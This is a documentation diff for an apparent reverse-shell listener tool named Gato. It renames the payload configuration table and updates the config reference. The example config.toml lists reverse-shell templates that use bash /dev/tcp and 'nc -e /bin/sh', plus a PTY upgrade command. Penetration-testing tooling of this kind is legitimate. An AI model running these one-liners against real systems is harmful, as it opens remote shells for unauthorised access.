@@ -82,6 +82,8 @@ Gato searches for `config.toml` in the following order:
 
 If `--config` is provided and the file does not exist, Gato returns an error instead of silently falling back to defaults.
 
+Payloads are configured under `[payloads]`. Existing configurations that use the old `[revers]` table must be updated.
+
 ### Example `config.toml`
 
 ```toml
@@ -99,10 +101,9 @@ recipe = [
     "script -qc /bin/bash /dev/null"
 ]
 
-# The TOML key is [revers] for backward compatibility.
-[revers]
+[payloads]
 selected = 0
-revers = [
+templates = [
     "bash -i >& /dev/tcp/%s/%s 0>&1",
     "nc -e /bin/sh %s %s"
 ]
@@ -121,8 +122,8 @@ method = "devtcp"
 | `listener.port` | Port to listen on. Default: `4242`. |
 | `interface.name` | Local interface used to discover the IP advertised to the remote host for file transfers. |
 | `shell.recipe` | Commands sent after a connection is established to prepare the remote PTY. |
-| `revers.selected` | Zero-based index of the preferred payload. |
-| `revers.revers` | Payload templates. A template may contain one `%s` (host) or two `%s` placeholders (host, then port). |
+| `payloads.selected` | Zero-based index of the preferred payload. |
+| `payloads.templates` | Payload templates. A template may contain one `%s` (host) or two `%s` placeholders (host, then port). |
 | `transfer.timeout` | Seconds to wait for the remote host to connect back. Default: `30`. |
 | `transfer.port_start` | Local TCP port used for transfers. `"0"` selects an ephemeral port. |
 | `transfer.method` | Transfer backend: `devtcp` (default) or `netcat`/`nc`. |
